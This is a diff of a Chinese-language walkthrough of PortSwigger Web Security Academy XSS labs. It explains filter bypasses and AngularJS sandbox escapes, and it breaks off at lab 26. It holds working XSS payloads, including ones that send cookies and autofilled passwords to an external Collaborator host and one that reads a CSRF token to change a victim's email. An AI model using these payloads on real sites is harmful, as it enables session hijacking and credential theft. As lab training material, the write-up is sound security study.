@@ -13,15 +13,15 @@ date: 2026-12-27 20:24:00
 
 <!-- more -->
 
-## 1. 第一关
+## 1. 反射型无过滤
 
 - 反射型，无过滤
 
-## 2. 第二关
+## 2. 存储型无过滤
 
 - 存储型，无过滤
 
-## 3. 第三关
+## 3. document.write 拼接
 
 - 前端查询源码：
 
@@ -37,24 +37,24 @@ date: 2026-12-27 20:24:00
 </script>
 ```
 
-- DOM 型无过滤；搜索结果与评论都经过实体编码后展示，服务端模板回显处无法注入
-- 查询动作的代码直接把 URL 参数拼进 `document.write`，存在注入点
-- 提前闭合 `document.write` 中的 `img` 标签，让后面的 `<script>` 逃逸出来
-- 真正的查询由后端完成，该函数只负责记录跟踪
-- F12 的“元素”面板可直接查看解析后的 DOM，对前端分析降噪明显
+- DOM 型无过滤；搜索和评论都被实体编码后展示，服务端模板回显处打不通
+- 做查询动作时代码块直接取 URL 后的参数进行拼接，存在 XSS：提前闭合 `document.write` 中的 `img` 标签，让 `script` 标签逃逸出来即可
+- 输入在 JS 运行时被提取，再进行拼接
+- 真正的查询由后端完成，这个函数只做记录跟踪
+- F12 的“元素”面板可以直接看到解析后的 DOM，对前端分析降噪效果很好
 
-## 4. 第四关
+## 4. innerHTML 与事件属性
 
-- 输出点改为 `innerHTML`，不能直接执行 `<script>`，也没有可逃逸的标签
-- 改用事件属性，输入 `<img src=null onerror=alert(1)>` 即可
+- 输出方法变成 `innerHTML`，不能直接写 `script`，也没有标签可供逃逸
+- 选择事件属性，输入 `<img src=null onerror=alert(1)>` 即可
 
-## 5. 第五关
+## 5. 超链接伪协议
 
-- 超链接注入：feedback 页面无过滤提取 `returnPath` 参数作为链接地址，初始值为 `/`，本意是点击 back 返回主页
-- `.attr()` 不解析 HTML，输入被当作原始文本，闭合逃逸失效
-- 改用 `javascript:` 伪协议，payload：`javascript:alert(1)`
+- 超链接注入：feedback 页面有个方法无过滤提取 `returnPath` 参数作为超链接，初始值设为 `/` 即根目录，本意是点击 back 能跳转回主页，但没有限制输入
+- `.attr()` 不解析 HTML，会把输入当作原始文本处理，所以闭合逃逸失效
+- 采用 JavaScript 伪协议，在超链接中执行命令：`javascript:alert(1)`
 
-## 6. 第六关
+## 6. jQuery 选择器与 hashchange
 
 - 前端监听 `hashchange` 的源码：
 
@@ -68,45 +68,44 @@ date: 2026-12-27 20:24:00
 ```
 
 - jQuery 选择器注入
-- 前端监听 `hashchange`，把 `#` 后的内容 URL 解码后拼进 jQuery 选择器，在 class 为 `blog-list` 的 section 中筛选 h2 文本包含该内容的项，并滚动到对应位置
-- 低版本 jQuery 遇到含 HTML 标签的字符串会当作 HTML 解析并创建 DOM 元素，而非纯选择器文本
-- 直接在 `#` 后写 script 不触发弹窗，改用 `img` 事件属性，本地触发成功但未通关：通关条件是让模拟受害者的浏览器弹窗，需要自动改变 `#` 后的内容
-- 逻辑绑定在 `hashchange` 上，页面加载时 hash 已固定，不会触发；先用 `<iframe>` 预加载页面，加载完成后在 `onload` 中修改 `src` 追加 payload
+- 调用浏览器窗口对象监听 `hashchange` 事件（`#` 后面部分发生变化），将 `#` 后内容 URL 解码后放入 jQuery 选择器，再寻找 class 为 `blog-list` 的 section，在 `h2` 标题中筛选文字包含该变量的内容，然后滚动到页面相关位置
+- 低版本 jQuery 传入的字符串包含 HTML 标签时，会将其作为 HTML 解析并创建 DOM 元素，而不是纯选择器文本
+- 尝试直接在 `#` 后输入 `script` 弹窗，不触发；猜测是与 `innerHTML` 相似的解析规则导致；改为 `img` 事件属性，成功触发，但没有通关
+- 这关的通关条件是通过漏洞点让模拟受害者的浏览器弹窗，也就是需要自动变更 `#` 后面的内容
+- 逻辑绑定在 `hashchange` 上，直接在 `#` 后拼接 payload，hash 不会变化，无法触发；因此先用 `<iframe>` 预加载网站，加载完成后在 `onload` 中修改 `src` 追加 payload：
 - payload：
 
 ```html
 <iframe src="https://0aab005704cc84b7830a19ce0006007b.web-security-academy.net/#" onload="this.src += '<img src=x onerror=alert(1)>'"></iframe>
 ```
 
-- 把 payload 放进攻击服务器，选择 deliver exploit to victim 即可
+- 将 payload 放进攻击服务器，deliver exploit to victim 即可
 
-## 7. 第七关
+## 7. 属性闭合逃逸
 
-- 反射点在搜索框，`<input type=text placeholder='Search the blog...' name=search value="...">`
-- 尖括号被编码为 `&lt;`、`&gt;`，无法创建新标签，只能提前闭合 `value` 属性，在已有标签内追加事件属性
+- 查看前端源码，由 `<input type=text placeholder='Search the blog...' name=search value="&lt;script&gt;alert(1)&lt;/script&gt;">` 得知尖括号被编码，无法通过创建标签执行代码
+- 只能提前闭合逃逸出来，借用已有标签增加新的事件属性
 - payload：`" onmouseover="alert(1)`
-- `onclick` 也能触发，但不判定通关
+- 尝试 `onclick` 能触发，但不显示 solve
 
-## 8. 第八关
+## 8. 评论超链接伪协议
 
-- 引号被编码，无法闭合属性逃逸
-- 评论中的网址会被插入超链接标签，且内容可控，改用 `javascript:` 伪协议
+- 提示双引号被编码，即无法闭合逃逸
+- 尝试后发现评论中的网址会被插入超链接标签中，且内容可控，使用 JavaScript 伪协议
 
-## 9. 第九关
+## 9. 单引号逃逸与表达式求值
 
-- 前端对网址做了 `pattern="(http:|https:).+"` 校验
-- 抓包改包，或用 F12 删除本地 DOM 限制，均返回 `invalid website`，说明后端也做了校验，注入点不在这里
-- 重新查看前端源码：输入先被单引号包裹，再经 `document.write` 编码后拼进追踪统计；保存的网址处也有编码
-- 目标转为在变量取值时触发：后端编码尖括号，无法新建标签，但单引号上下文仍可闭合
-- payload：`'-alert(1)-'`
-- **原理**
-  - 两端的 `'` 闭合字符串，中间的减号让解析器进入算术运算状态，先对 `alert(1)` 求值并执行
-  - 减号把两段字符串连接成表达式 `'' - alert(1) - ''`，避免两个字符串直接相邻报语法错误
-- `';alert(1)//` 同样可行：闭合整句后插入新语句，借用上下文的 `script` 标签
+- 前端对输入网址做了限制：`<input pattern="(http:|https:).+" type="text" name="website">`，但前端的防护措施都是无效的，BP 抓包改包即可，同样使用 JavaScript 伪协议
+- 另一种办法是直接 F12 删除本地 DOM 里的限制
+- 两种办法全部失败，返回 `invalid website`，说明后端可能也做了过滤，注入点不在这里
+- 重新看前端源码：先用单引号包裹输入，再用 `document.write` 把编码后的输入拼接到追踪统计中；目标是在变量获取的时候就触发弹窗，但后端编码尖括号，无法创建新标签
+- 输入 `'-alert(1)-'`：两端引号闭合左右引号，中间用减号使解析器进入计算状态，先尝试将 `alert(1)` 计算求值，由此执行 `alert(1)`
+- 减号在这里起到连接两个字符串、防止语法错误的作用，让表达式为 `空串 减 alert(1) 减 空串`，而不是两个字符串直接挨着导致报错
+- `';alert(1)//` 也能通过，即闭合整句话插入新命令，借用上下文里的 `script` 标签
 
-## 10. 第十关
+## 10. 闭合 select 标签
 
-- 查询库存页面的前端源码：
+- 由查询库存页面的源码获得：
 
 ```html
 var stores = ["London","Paris","Milan"];
@@ -124,25 +123,28 @@ for(var i=0;i<stores.length;i++) {
 document.write('</select>');
 ```
 
-- 取 URL 参数 `storeId`，用 `document.write` 拼进下拉选项，无过滤
-- 先闭合 `select` 标签，再写事件属性，payload：`&storeId=</select><img src=null onerror=alert(1) >`
+- 逻辑是从 URL 参数 `storeId` 获取值，然后用 `document.write` 拼接进下拉选项中，无过滤，存在注入点
+- 先闭合 `select` 标签，再写一个事件属性即可
+- payload：`&storeId=</select><img src=null onerror=alert(1) >`
 
-## 11. 第十一关
+## 11. AngularJS 插值沙箱
 
-- AngularJS 框架：`ng-app` 是启动标记，带有 `ng-app` 的节点会被框架接管做模板处理，`{{表达式}}` 为插值语法，自动计算并执行
-- AngularJS 有自己的表达式作用域，`alert` 这类全局函数不在作用域内，直接调用会报错
-- 需要沿对象链取到 `Function` 再执行：
+- AngularJS 是前端 JS 框架，`ng-app` 是它的启动标记；若 HTML 节点带有 `ng-app`，它便会接管此区块，将其中的内容做模板处理
+- `{{表达式}}` 是它的插值语法，会自动计算其中的表达式并执行
+- AngularJS 有自己的表达式沙箱/作用域，`alert` 这类全局函数通常不在作用域里，直接写可能报错找不到 `alert`，因此要通过 JS 对象链获取 `Function` 去执行 `alert`
+- 常见 payload：
   - `{{constructor.constructor('alert(1)')()}}`
   - `{{$on.constructor('alert(1)')()}}`
 - **原理**
   - `constructor` 是对象的构造函数
-  - `constructor.constructor` 指向 `Function`
-  - `Function('alert(1)')()` 动态创建并执行函数，调用全局 `alert(1)`
-- 主体标签含有 `ng-app`，直接在输入框注入即可
+  - `constructor.constructor` 能拿到 `Function`
+  - `Function('alert(1)')()` 动态创建并执行函数，就调用了全局 `alert(1)`
+- 前端源码可以看到主体标签中含有 `ng-app`，所以直接在输入框注入即可
 
-## 12. 第十二关
+## 12. eval 与反斜杠逃逸
 
-- 前端源码 `searchResults.js`：
+- 反射型 DOM，输入被处理为 `search-results` 回显；在源代码中获取 `searchResults.js` 文件，找到 source 与 sink 点
+- `xhr.onreadystatechange = function()` 是等待异步请求状态变化时回调，请求完成且状态码为 200 时，拿返回结果用 `eval` 执行：
 
 ```js
 function search(path) {
@@ -157,15 +159,13 @@ function search(path) {
     xhr.send();
 ```
 
-- 反射型 DOM，输入被处理为 `search-results` 回显
-- 请求完成且状态码为 200 时，直接 `eval` 响应文本
-- 目标为获取响应体结构，再按结构构造闭合逃逸，注入执行语句
-- F12 网络面板中 `search-results?search=xx` 的响应为 `{"results":[],"searchTerm":"xx"}`，可知输入落在 `searchTerm` 的字符串值内
-- 逐字符测绘转义黑名单，发现反斜杠 `\` 本身未被转义，可用它逃逸字符串
+- 目标明确为获取后端返回的响应体结构，再根据结构构造闭合逃逸，将执行语句注入
+- 在 F12 的网络中找到 `search-results?search=xx` 的响应内容为 `{"results":[],"searchTerm":"xx"}`，由此得知输入内容被嵌入的位置
+- 通过改变输入字符测绘转义黑名单，发现转义符 `\` 本身没有被转义，可以通过输入转义符进行逃逸
 
-## 13. 第十三关
+## 13. escapeHTML 单次替换
 
-- 评论页前端源码：
+- 存储型 DOM；评论页面前端向后端请求数据后调用 `JSON.parse(this.responseText)`，把 JSON 转成 JS 数组（`JSON.parse` 不同于 `eval`，只按 JSON 语法解析数据，不将内容当作代码执行）：
 
 ```js
 function loadComments(postCommentPath) {
@@ -183,143 +183,138 @@ function loadComments(postCommentPath) {
     }
 ```
 
-- 存储型 DOM：评论页源码中，前端取回数据后调用 `JSON.parse(this.responseText)` 转为数组
-- `JSON.parse` 不同于 `eval`，只按 JSON 语法解析，不把内容当代码执行
-- 漏洞在 `escapeHTML`：用 `replace` 转义尖括号，但只替换第一次出现的 `<` 和 `>`
-- 后端同时对 `/` 做了实体编码，闭合标签不可行，改用 `img` 事件属性
-- 在 payload 前加一对空尖括号 `<>`，让第一次替换作用在空标签上，后面的真正标签不再被处理
+- 漏洞点在 escape 函数上：对尖括号使用 `replace` 方法进行转义替换，但只对第一次生效
+- 测试发现后端似乎还对 `/` 进行了实体编码，因此使用 `img` 事件属性
+- 在语句前加入一对尖括号，使得替换函数失效
 - payload：`<><img src=null onerror=alert(1)>`
 
-## 14. 第十四关
+## 14. 属性爆破与 onresize
 
-- 提示禁止几乎所有标签、属性、方法
-- Burp 爆破标签，返回 200 的只有 `body`
-- 用 `<body $$=x>` 继续爆破属性，返回 200 的数量较多
+- 提示禁止几乎所有标签、属性、方法，使用 BP 进行爆破，返回 200 的为 `body` 标签
+- 将 payload 改为 `<body $$=x>` 再次爆破可用属性，返回 200 的数量较多：
 
 ![爆破可用属性](01-level14-bruteforce.png)
 
-- 选用加载时自动触发的 `onresize`（页面尺寸变化时触发）
-- 用 `iframe` 预加载页面，`onload` 中改变框体宽度触发 `onresize`
-- payload：
+- 选择满足题意（加载时能够自动触发）的事件属性 `onresize`（页面大小发生变化时触发）
+- 使用 `iframe` 进行内嵌窗口预加载，`onload` 事件自动改变页面大小，然后 `onresize` 执行命令：
 
 ```html
 <iframe src="https://0acb0051042f55ca89eacda6007a0068.web-security-academy.net/?search=%3Cbody%20onresize=print()%3E" onload=this.style.width='100px'></iframe>
 ```
 
-- 解码后为：预加载一个带 `body onresize=print()` 的页面，加载完成后改变页面尺寸触发执行
+- 解码后即为 `网址?search=<body onresize=print()>` 加 `onload=this.style.width='100px'`，先预加载一个“会在页面大小发生变化后触发命令”的网址，再添加“预加载完成后改变页面大小”的事件属性
 
-## 15. 第十五关
+## 15. 自定义标签与 onfocus
 
 - 提示禁止除自定义标签外的所有标签
-- 非标准标签在 HTML5 解析时创建为 `HTMLUnknownElement`，正常进入 DOM 树，具备全局属性与全局事件
-- 用自定义 `<xss>` 标签配合全局事件 `onfocus`，两种触发方式：
-  - `tabindex="1"` 让标签进入 Tab 顺序变为可聚焦元素，`autofocus` 在页面加载时自动聚焦：`<xss tabindex="1" autofocus onfocus="alert(document.cookie)">`
-  - URL 锚点：设置 `id="x"`，浏览器加载后滚动并聚焦到该元素：`<xss id="x" tabindex="1" onfocus="alert(document.cookie)">`
-- 写一个页面用 `<script>` 做 `location` 重定向
+- 如果不是标准标签，HTML5 解析的时候会创建类型为 `HTMLUnknownElement` 的元素，正常放进 DOM 树中，此标签具有正常标签的功能（全局属性、全局事件等）
+- 创建一个 `xss` 标签，使用全局事件触发命令执行，选择 `onfocus`，有三种触发方法：
+  - 先使用 `tabindex="1"` 让未知标签进入 Tab 顺序，变为可聚焦元素
+  - `autofocus` 属性，页面加载自动聚焦：`<xss tabindex="1" autofocus onfocus="alert(document.cookie)">`
+  - URL 锚点 `#x`：设置 `id="x"`，锚点会在浏览器加载后自动滚动并聚焦到 `id="x"` 的元素：`<xss id="x" tabindex="1" onfocus="alert(document.cookie)">`
+- 写一个简单的网页，用 `script` 标签包裹 `location` 重定向
 - `autofocus` payload 实测成功：
 
 ```html
 <script>location = 'https://0a23008403d426e180ab44e4006500ea.web-security-academy.net/?search=%3Cxss+tabindex%3D1+autofocus+onfocus%3Dalert%28document.cookie%29%3E';</script>
 ```
 
-- `#x` 方案失败，排错发现 `#` 不能编码，编码后会被当作查询参数的一部分；修正后成功：
+- `#x` 失败，排错后得知 `#` 不能编码，否则会被当作查询参数的一部分；更改后成功：
 
 ```html
 <script>location = 'https://0ad500c603b5b5c1819549ee00be006b.web-security-academy.net/?search=%3Cxss%20id%3D%22x%22%20tabindex%3D%221%22%20onfocus%3D%22alert(document.cookie)%22%3E#x';</script>
 ```
 
-## 16. 第十六关
+## 16. SVG 动画 onbegin
 
-- Burp 爆破出可用标签：`animatetransform`、`image`、`svg`、`title`
-- 用 `svg` + `animatetransform` 继续爆破出可用事件 `onbegin`
-- `svg` 常见的 `onload` 与 `script` 解析实体两种用法都被禁，改用 `animatetransform`
+- BP 爆破出所有能使用的标签：`animatetransform`、`image`、`svg`、`title`
+- 采用 `svg` + `animatetransform` 继续爆破出可用事件 `onbegin`
+- `svg` 常见的 `onload` 与 `script` 标签解析实体编码两种用法在这里都被禁，因此选择 `svg` + `animatetransform`
 - **原理**
-  - `svg` 标签让浏览器进入 SVG 解析环境，只有在该环境中 `animatetransform` 才被当作 SVG 动画元素
-  - 动画开始播放时自动触发 `onbegin`
+  - `svg` 与 `animatetransform` 存在语法依赖：`svg` 标签会让浏览器进入 SVG 解析环境
+  - 只有在该环境中，`animatetransform` 才会被浏览器当成 SVG 动画元素
+  - 当动画开始播放时，自动触发 `onbegin` 事件
 - payload：`<svg><animatetransform onbegin=alert(1)>`
 
-## 17. 第十七关
+## 17. canonical 链接与 accesskey
 
-- 输入被反射到规范链接（canonical link）标签中，尖括号被转义，无法新建标签；引号未转义，可提前闭合属性
-- 追加 `accesskey='x' onclick='alert(1)'`
+- 输入被反射到页面的规范链接（canonical link）标签中，尖括号被转义，无法注入新标签；引号没被转义，因此提前闭合属性，通过追加新属性实施 XSS 攻击
+- 增加 `accesskey='x' onclick='alert(1)'`
 - **原理**
-  - `accesskey` 是全局属性，为元素绑定快捷键；link 元素不在页面上显示，无法直接点击
-  - Chrome 中按下对应的组合键会激活该元素，触发 `onclick`
+  - `accesskey` 是给 link 元素设置快捷键为 `x`，它是 HTML 全局属性，作用是把某个按键绑定到元素上
+  - 在 Chrome 里按下对应的 accesskey 组合键会激活/点击这个元素，进而触发它的 `onclick`
+  - 这样就弥补了 link 元素不回显在页面上、无法点击的缺陷
 - payload：`%27accesskey%3D%27x%27onclick%3D%27alert(1)`
 
-## 18. 第十八关
+## 18. 闭合 script 标签
 
-- 变量定义处的前端源码：
+- 单引号和转义符被转义，无法通过转义转义符再闭合单引号逃逸
+- 输入常规 XSS 后进入前端查看源码，发现在 `document.write` 处的输入被编码了，那个位置不存在闭合逃逸的可能，同时此处模板固定，能够改变的只有参数值：
 
 ```js
 var searchTerms = '<script>alert(1)</script>';
 document.write('<img src="/resources/images/tracker.gif?searchTerms='+encodeURIComponent(searchTerms)+'">');
 ```
 
-- 单引号与反斜杠都被转义，无法通过转义反斜杠闭合字符串
-- 常规输入后查看源码：`document.write` 处的输入经过编码，模板固定，只改变参数值，该处无法逃逸
-- 变量定义处直接取值且未过滤，输入被原样放进 `<script>` 内的 JS 字符串
-- 用 `</script>` 提前闭合脚本块，再开新的 `<script>`
+- 但前面定义并获取变量值的时候没有做过滤（输入被提取出来直接放进源码），可以用 `script` 结束标签提前闭合，让后面的部分逃逸出来
 - payload：`</script><script>alert(1)</script>`
 
-## 19. 第十九关
+## 19. 反斜杠转义逃逸
 
-- 尖括号、双引号被编码，单引号被转义，但反斜杠本身未转义
-- 输入反斜杠抵消转义，再闭合单引号逃逸；分号结束语句，在 `script` 内执行 `alert`，末尾 `//` 注释掉剩余语句
+- 尖括号、双引号被编码，单引号被转义，但没有转义转义符 `\`
+- 直接转义转义符并闭合单引号逃逸，分号结束语句，在 `script` 标签内执行 `alert`
+- `//` 双斜杠注释掉后面的语句，防止报错
 - payload：`\';alert(1)//`
 
-## 20. 第二十关
+## 20. 事件属性实体编码
 
-- 存储型：尖括号、双引号被编码，单引号、反斜杠被转义，没有直接闭合逃逸的空间
-- 发普通评论后发现网址会被插入为超链接元素，并带有 `onclick` 事件
-- 事件属性值会在交给 JS 执行前先被 HTML 解析器解码，用 `&apos;` 表示单引号可绕过单引号转义
-- payload：`http://www.q.com&apos;);alert(1)//`
-- 能正常弹窗，但题目未判定通关
+- 存储型：尖括号、双引号被编码，单引号、转义符被转义，没有逃逸空间
+- 发普通评论后发现网址会被插入为超链接元素，并且有 `onclick` 触发
+- 事件属性值中的实体编码会先被解析器解码还原再执行，所以拦截是无效的
+- payload：`http://www.q.com&apos;);alert(1)//`（能够弹窗，但由于题目判定问题，无法显示已完成）
 
-## 21. 第二十一关
+## 21. 模板字符串插值
 
-- 单双引号、尖括号、反斜杠、反引号均被编码，常规闭合逃逸失效
-- 输入被放进模板字符串中；模板字符串支持 `${表达式}` 插值，表达式会被求值执行
+- 单双引号、尖括号、反斜杠、反引号均被编码
+- 输入被放进反引号中，属于模板字符串，具有可以在字符串内部用 `${表达式}` 直接嵌入并执行 JS 表达式的特殊功能
 - payload：`${alert(1)}`
 
-## 22. 第二十二关
+## 22. 外带 cookie 登录
 
-- 存储型 XSS，目标是窃取 bot 的 cookie 并登录其账号
-- bot 只能出网到 Burp 内置 Collaborator，外带地址使用 Collaborator 域名
-- cookie 中的特殊字符会截断请求，先经 `encodeURIComponent` 编码再拼进查询串
+- 利用存储型 XSS 窃取 bot 的 cookie 并登录，限制只能出网到 BP 内置 Collaborator
+- 获取数据的时候记得编码一下，防止特殊字符把请求截断
 - payload：
 
 ```html
 <script>new Image().src="https://1pr60xazfuegfa2qg5b3lv9gy74ysqgf.oastify.com/?c="+encodeURIComponent(document.cookie);</script>
 ```
 
-- Collaborator 收到请求，解码 `c` 参数得到 `secret=xwPajjJBw6iwBQ2jnhu0Gba5z5HnDe24; session=pQ54E2pWbneiCvDx4le9NiNJi2Fulacl`
-- 用解析出的 `session` 登录，通关
+- 成功取得 cookie，URL 编码后的形式解码为 `secret=xwPajjJBw6iwBQ2jnhu0Gba5z5HnDe24; session=pQ54E2pWbneiCvDx4le9NiNJi2Fulacl`
+- 拿着解码后的 `session` 登录，即可通关
 
-## 23. 第二十三关
+## 23. 自动填充账密窃取
 
-- 目标是通过密码管理器的自动填充获取账号密码
-- 在评论中注入 `username` 与 `password` 两个输入框，密码管理器自动填入后，密码框的 `onchange` 触发外带
-- 用 `new Image().src` 把 `username.value` 与 `this.value` 拼到 Collaborator 的查询串中
+- 目标改为获取账号密码：在评论中注入两个输入框，分别为 `username` 与 `password`
+- 利用密码管理器的自动填充功能触发 `onchange` 事件，用 `new Image().src` 把输入框中的值拼接到 URL 出网即可
 - payload：
 
 ```html
 <input name=username id=username><input type=password name=password onchange="if(this.value.length) new Image().src='http://1pr60xazfuegfa2qg5b3lv9gy74ysrgg.oastify.com/?u='+encodeURIComponent(username.value)+'&p='+encodeURIComponent(this.value)">
 ```
 
-- `if(this.value.length)` 保证输入框有值时才发送，避免空值请求
-- Collaborator 请求中出现 `u=administrator&p=ainh6n05shmdxi13u04y`：
+- 使用 `if` 判断，当当前输入框内值的长度大于 0 即为真时才触发，将两个值分别作为两个变量发送
+- 在发送至 Collaborator 的请求包中得到账户名为 `administrator`，密码为 `ainh6n05shmdxi13u04y`：
 
 ![Collaborator 收到账号密码](02-level23-collaborator.png)
 
 - 用该账号密码登录，通关
 
-## 24. 第二十四关
+## 24. 同源读取 csrf token
 
-- 存储型 XSS，目标是在 CSRF 防护开启的情况下修改 bot 的邮箱
-- XSS 在 bot 的页面上下文中执行，可直接读取页面里的 csrf token，再带着 token 发 POST 请求，使 CSRF 防护失效
-- `new Image` 只能发 GET，改用 `XMLHttpRequest`：先 GET `/my-account` 取 token，再 POST `/my-account/change-email`
-- payload：
+- 存储型 XSS 绕过 CSRF 防御修改邮箱
+- XSS 在 bot 当前页面上下文中执行，具备直接读取页面中 csrf token 的能力，进而带着此 token 通过 POST 方法发起请求，使 CSRF 防御失效
+- `new Image` 只能发起 GET，因此此处失效
+- 评论中输入即可：先设置 `onload` 异步回调发 POST 请求，再从 my-account 界面获取 token
 
 ```html
 <script>
@@ -336,85 +331,101 @@ document.write('<img src="/resources/images/tracker.gif?searchTerms='+encodeURIC
 </script>
 ```
 
-- 请求处理器用正则取出 `/my-account` 响应中的 `csrf` 值，再作为参数提交新邮箱
+## 25. AngularJS 无引号沙箱逃逸
 
-## 25. 第二十五关
+- 漏洞成因（客户端模板注入 CSTI）：服务器遍历所有 GET 参数，把参数名直接拼进控制器代码 `$parse(key)`，而 `$parse` 会把这个字符串当 Angular 表达式编译执行
+- 参数值里的引号会被实体编码（`'` → `&apos;`、`"` → `&quot;`），所以表达式里写不了字符串字面量，题目还禁用了 `$eval`：
 
-- 漏洞为客户端模板注入：服务端遍历 GET 参数，把参数名直接交给 `$parse` 当 Angular 表达式编译执行
-- 参数值中的引号会被实体编码，表达式里写不了字符串字面量，`$eval` 也被禁用
+```js
+angular.module('labApp', []).controller('vulnCtrl', function($scope, $parse) {
+    $scope.query = {};
+    var key = 'search';
+    $scope.query[key] = '1';
+    $scope.value = $parse(key)($scope.query);
+    var key = 'toString().constructor.prototype.charAt=[].join;[1]|orderBy:toString().constructor.fromCharCode(...)';
+    $scope.query[key] = '1';
+    $scope.value = $parse(key)($scope.query);   // ← 表达式在这里进 $parse
+});
+```
+
+- URL 里哪些符号要编码、哪些必须裸写：
+  - `&` 必须裸写：用来切出第二个参数，让整段表达式变成参数名；写成 `%26` 时它只是 `search` 值里的普通字符，既让 `search` 值达到 165 字符撞上 ≤120 的长度限制，又让 payload 掉回参数值里，永远不会进 `$parse`
+  - `%3d`（`=`）必须编码：服务器按原始 `=` 拆参数名/值，编码后 `charat=[].join;...` 中的 `=` 不会提前截断参数名，等参数名 URL 解码时才还原进 `var key`
+  - 末尾裸 `=1` 只是 URL 层的参数分隔符，给出第二个参数的值 `1`（页面显示 `1 search results`），它不进入 `$parse` 表达式
+- 无引号造出 `String`：`$scope.query` 从原型链继承了 `toString()`，调用它免费得到一个字符串，再 `.constructor` 拿到 `String`（`ensureSafeObject` 只拦 `b.constructor === b` 的自引用 Function、`window`、DOM 节点等，不拦 `String`），于是 `String.fromCharCode(数字...)` 可以把 ASCII 码拼成任意字符串
+- `toString().constructor.prototype.charAt=[].join` 打瞎的是词法分析器，不是“检查 constructor/alert 敏感词的 charAt”：
+  - Angular 1.4.4 的 `lex()` 用 `this.text.charAt(this.index)` 取单个字符，再交给 `isIdent()` 判断 `"a" <= ch && ch <= "z" || "A" <= ch && ch <= "Z" || "_" === ch || "$" === ch`
+  - 替换 `String.prototype.charAt` 为 `[].join` 后，`s.charAt(i)` 实际执行 `[].join.call(s, i)`，返回 `"x2=2a2l2e2r2t2(212)"` 这类长串；按 JS 字符串比较 `"a" <= "x2=2a2..." <= "z"` 恒为真，于是 `}`、`;`、`(`、`/` 全被当成合法标识符字符，语法检查失效
+  - 沙箱本身没有按名字黑名单 `alert`；它靠 `ensureSafeMemberName`（拦 `__proto__` 等危险属性名）、`ensureSafeObject`（拦 `window`/Function 自引用）、`ensureSafeFunction`（拦 `call`/`apply`/`bind`）检查
+- `orderBy` 做二次编译入口：`[1]|orderBy:toString().constructor.fromCharCode(数字...)=1`
+  - `|` 是 Angular 过滤器语法（不是 JS 按位或），`[1]` 提供必需的数组，冒号后是传给过滤器的谓词参数
+  - `orderBy` 内部会把冒号后的谓词字符串再次交给 `$parse` 编译求值，相当于沙箱里现成的二次 eval；它之所以能执行 JS 是因为这个二次编译，而不是“排序”本身
+  - 污染语句必须在利用语句之前，用 `;` 串在同一条表达式里：第一段先完成 `charAt` 全局污染，等 `orderBy` 第二次编译谓词时词法器已失效，顺序不能反
 - payload：
 
 ```text
-https://<LAB>.web-security-academy.net/?search=1&toString().constructor.prototype.charAt%3d[].join;[1]|orderBy:toString().constructor.fromCharCode(120,61,49,125,32,125,32,125,59,97,108,101,114,116,40,49,41,47,47)=1
+https://<你的靶场ID>.web-security-academy.net/?search=1&toString().constructor.prototype.charAt%3d[].join;[1]|orderBy:toString().constructor.fromCharCode(120,61,49,125,32,125,32,125,59,97,108,101,114,116,40,49,41,47,47)=1
 ```
 
-- URL 中各部分的作用：
-  - `&` 必须裸写，用于切出第二个参数，让整段表达式成为参数名；写成 `%26` 后会落回 `search` 的值，既超过 120 字符限制，也不会进入 `$parse`
-  - `%3d` 必须编码，避免服务器按原始 `=` 提前拆开参数名；参数名解码后才还原为 `charAt=[].join`
-  - 末尾裸 `=1` 只是 URL 参数分隔符，给出第二个参数的值，不进入 `$parse` 表达式
-- **原理**
-  - 无引号构造 `String`：`$scope.query` 沿原型链继承 `toString()`，调用后得到字符串，再取 `.constructor` 得到 `String`；沙箱的 `ensureSafeObject` 只拦自引用 Function、`window`、DOM 节点等，不拦 `String`
-  - `String.fromCharCode(...)` 用 ASCII 码拼出任意字符串，避开引号过滤；上面的数字串解码为 `x=1} } };alert(1)//`
-  - `toString().constructor.prototype.charAt=[].join` 破坏词法判断：Angular 1.4.4 的 `lex()` 用 `s.charAt(i)` 取字符判断是否为合法标识符，替换后变成 `[].join.call(s, i)`，返回超长字符串；`"a" <= ch && ch <= "z"` 对首位为字母的长串恒真，`}`、`;`、`(`、`/` 全被当成合法标识符字符
-  - `[1]|orderBy:...` 是二次编译入口：`|` 是 Angular 过滤器语法，`orderBy` 会把冒号后的谓词字符串再交给 `$parse` 编译，相当于沙箱内的二次求值；必须先完成 `charAt` 污染，`orderBy` 二次编译时才不报错，顺序不能反
-  - 生成代码体外层有三层花括号，三个 `}` 依次闭合 `if(s){`、`if(!(v6)){`、`var fn=function(...){`，让 `alert(1)` 落到顶层执行，`//` 注释剩余代码
-  - 沙箱不按名字黑名单拦 `alert`，而在 `ensureSafeMemberName`、`ensureSafeObject`、`ensureSafeFunction` 中检查危险属性与调用；因此要跳出 `$scope` 作用域，才能调用全局 `alert`
-- 黑盒探测花括号层数：故意让 `new Function` 报语法错，Chrome 控制台会打印出错的整行生成代码，括号结构直接暴露；把 `fromCharCode` 的参数缩为只生成 `x=1}` 的 `120,61,49,125` 即可测层数
+- 数字串解码为 `x=1} } };alert(1)//`，花括号不在前端源码里，是 `$parse` 编译 `orderBy` 谓词时拼出来的 `new Function` 代码体，注入点被三层花括号包着，所以三个 `}` 一层层闭掉，`alert(1)` 才落到顶层 window 执行，`//` 注释掉后面残余代码：
+
+  ```js
+  "use strict";
+  var fn = function(s, l, a, i) {
+    var v5, v6 = l && ('...' in l);
+    if (!(v6)) {
+      if (s) { v5 = s.x=1 } } };alert(1)//;}}
+    else { v5 = l.x=1 } } };alert(1)//;}
+    return v5;
+  };
+  ```
+
+  - 三个 `}` 依次对应 `if(s){`、`if(!(v6)){`、`var fn=function(...){`
+  - 不能直接在花括号里写 `alert`，因为 `s` 是 `$scope` 不是 window，Angular 会把 `alert` 编译成 `s.alert`，找不到就是 undefined 调用直接跳过；外面还包着 `ensureSafeFunction` 和 `ensureSafeObject`，所以必须跳出去
+  - 黑盒怎么知道有几层花括号：故意让 `new Function` 报语法错，Chrome Console 的 `SyntaxError` 会把出错那一整行生成代码直接打出来，括号结构自己就露出来了；探针就是把 `fromCharCode` 只生成 `x=1}`（`120,61,49,125`）：
 
 ```text
 ?search=1&toString().constructor.prototype.charAt%3d[].join;[1]|orderBy:toString().constructor.fromCharCode(120,61,49,125)=1
 ```
 
-## 26. 第二十六关
+## 26. CSP 下的 AngularJS 绕过
 
-- 同时受 CSP（`script-src 'self'`，禁内联 `<script>` 与 `on*` 原生事件属性，允许同源脚本）和 AngularJS 沙箱限制
-- Angular 检测到 CSP 后进入 CSP 模式，更换表达式解析方式，避免使用 `Function` 构造函数，第 25 关的 `charAt` 污染加 `orderBy` 二次编译失效
